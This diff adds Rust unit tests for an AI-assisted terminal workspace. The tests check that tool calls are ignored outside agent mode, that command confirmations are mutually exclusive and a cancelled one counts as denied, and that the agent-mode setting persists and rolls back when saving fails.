+                view.test_ai_streaming().is_none(),
+                "熔断后回路必须终止（不续发）"
+            );
+            let error = match view.test_ai_messages().last() {
+                Some(AiMessage::Assistant { error, .. }) => error.clone().unwrap_or_default(),
+                _ => String::new(),
+            };
+            assert!(
+                error.contains("步数达到上限") && error.contains("15"),
+                "上限尾注应携带配置值: {error}"
+            );
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+    }
+
+    /// 非代理模式收到 tool_calls（网关无视 tools 缺失的防御）：活动卡落
+    /// Ignored + 封板，绝不执行（在途态清空即未 spawn 驱动器）。
+    #[gpui::test]
+    fn non_agent_mode_ignores_incoming_tool_calls(cx: &mut TestAppContext) {
+        use crate::workspace::TOOL_IGNORED_RESULT_TEXT;
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        workspace.update(cx, |view, _cx| {
+            view.test_ai_messages_mut().push(AiMessage::User {
+                text: "跑".into(),
+                attachments: Vec::new(),
+            });
+            view.test_ai_messages_mut().push(AiMessage::Assistant {
+                text: String::new(),
+                thinking: String::new(),
+                error: None,
+                commands: None,
+                tool_calls: Vec::new(),
+            });
+            view.test_set_ai_streaming(AiStreamState {
+                config_name: "主力".into(),
+                agent_mode: false,
+                tool_steps: 0,
+                awaiting_confirm: None,
+            });
+        });
+        workspace.update(cx, |view, cx| {
+            view.test_apply_ai_events(
+                vec![AiStreamEvent::Done {
+                    stop_reason: None,
+                    usage: None,
+                    tool_calls: vec![ToolCallRequest {
+                        id: "call-x".into(),
+                        name: "run_command".into(),
+                        arguments_json: r#"{"command":"echo pwned"}"#.into(),
+                    }],
+                }],
+                cx,
+            );
+        });
+        workspace.read_with(cx, |view, _| {
+            let activities = view.test_ai_activities(1).expect("Ignored 卡应落账");
+            assert_eq!(activities.len(), 1);
+            assert_eq!(activities[0].status, AiToolStatus::Ignored);
+            assert_eq!(
+                activities[0].result_text.as_deref(),
+                Some(TOOL_IGNORED_RESULT_TEXT)
+            );
+            assert!(
+                view.test_ai_streaming().is_none(),
+                "忽略路径必须封板（绝不执行）"
+            );
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+    }
+
+    // —— 确认单槽互斥与结论槽（§6.6） ——
+
+    /// 用户首击防御：槽被占用（工具确认在挂）时 begin 直接 return，绝不
+    /// 覆盖既有确认态；工具确认取消（dismiss）落结论槽 (call_id, false)。
+    #[gpui::test]
+    fn confirm_slot_is_mutex_and_tool_deny_lands_outcome(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        workspace.update(cx, |view, _cx| {
+            // 预置一回合围栏卡
+            view.test_ai_messages_mut().push(AiMessage::User {
+                text: "问".into(),
+                attachments: Vec::new(),
+            });
+            view.test_ai_messages_mut().push(AiMessage::Assistant {
+                text: "```bash\necho hi\n```".into(),
+                thinking: String::new(),
+                error: None,
+                commands: Some(vec![AiCommand {
+                    command: "echo hi".into(),
+                    executed_on: None,
+                }]),
+                tool_calls: Vec::new(),
+            });
+            // 回路先占了槽（工具确认在挂）
+            view.test_place_tool_confirm("call-1", "sudo apt update");
+        });
+        // 用户点围栏卡「执行…」：槽被占，首击防御 return
+        workspace.update(cx, |view, cx| view.test_begin_ai_cmd_confirm(1, 0, cx));
+        workspace.read_with(cx, |view, _| {
+            let (command, pane, deny_reason) =
+                view.test_ai_tool_confirm().expect("工具确认不得被覆盖");
+            assert_eq!(command, "sudo apt update");
+            assert!(view.test_pane_running(pane));
+            assert_eq!(
+                deny_reason.as_deref(),
+                Some("sudo/doas 提权"),
+                "黑名单原因行应随确认态携带"
+            );
+            assert!(
+                view.test_ai_cmd_confirm().is_none(),
+                "围栏卡确认不得落位（槽被工具确认占用）"
+            );
+        });
+        // 取消工具确认（Esc/取消钮同路）：结论槽落拒绝，驱动器按 Denied 收口
+        workspace.update_in(cx, |view, window, cx| {
+            view.test_dismiss_ai_cmd_confirm(window, cx)
+        });
+        workspace.read_with(cx, |view, _| {
+            assert!(view.test_ai_tool_confirm().is_none(), "取消应清槽");
+            let (call_id, approved, _pane) = view
+                .test_ai_tool_confirm_outcome()
+                .expect("工具取消必须落结论槽");
+            assert_eq!(call_id, "call-1");
+            assert!(!approved, "取消 = 拒绝（回路按 Denied 配对收口）");
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+    }
+
+    // —— 代理模式开关持久化与落盘失败回滚（§6.1/S3） ——
+
+    /// 开关注换：落盘成功 → settings.ai_tools.agent_enabled 翻转且文件可见；
+    /// 落盘失败（路径不可写）→ 快照回滚（内存值保持原态，绝不「内存开着
+    /// 盘上还关着」的半态）。
+    #[gpui::test]
+    fn agent_toggle_persists_and_rolls_back_on_persist_failure(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("toggle");
+        workspace.update_in(cx, |view, _window, _cx| {
+            view.test_set_settings_save_path(dir.join("settings.toml"));
+        });
+        // 开：落盘成功
+        workspace.update(cx, |view, cx| view.test_toggle_ai_agent_mode(cx));
+        workspace.read_with(cx, |view, _| {
+            assert!(
+                view.test_settings().ai_tools.agent_enabled,
+                "代理模式应开启"
+            );
+        });
+        let saved = std::fs::read_to_string(dir.join("settings.toml")).unwrap();
+        assert!(saved.contains("agent_enabled = true"), "{saved}");
+        // 关：落盘成功
+        workspace.update(cx, |view, cx| view.test_toggle_ai_agent_mode(cx));
+        workspace.read_with(cx, |view, _| {
+            assert!(
+                !view.test_settings().ai_tools.agent_enabled,
+                "代理模式应关闭"
+            );
+        });
+        // 失败回滚：路径父目录换成一个**已存在的文件**（save_to 先
+        // create_dir_all 必失败），开启尝试被回滚
+        std::fs::write(dir.join("occupied"), b"not a dir").unwrap();
+        workspace.update_in(cx, |view, _window, _cx| {
+            view.test_set_settings_save_path(dir.join("occupied").join("settings.toml"));
+        });
+        workspace.update(cx, |view, cx| view.test_toggle_ai_agent_mode(cx));
+        workspace.read_with(cx, |view, _| {
+            assert!(
+                !view.test_settings().ai_tools.agent_enabled,
+                "落盘失败必须回滚快照（保持关闭态）"
+            );
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        let _ = std::fs::remove_dir_all(&dir);
+    }
 }
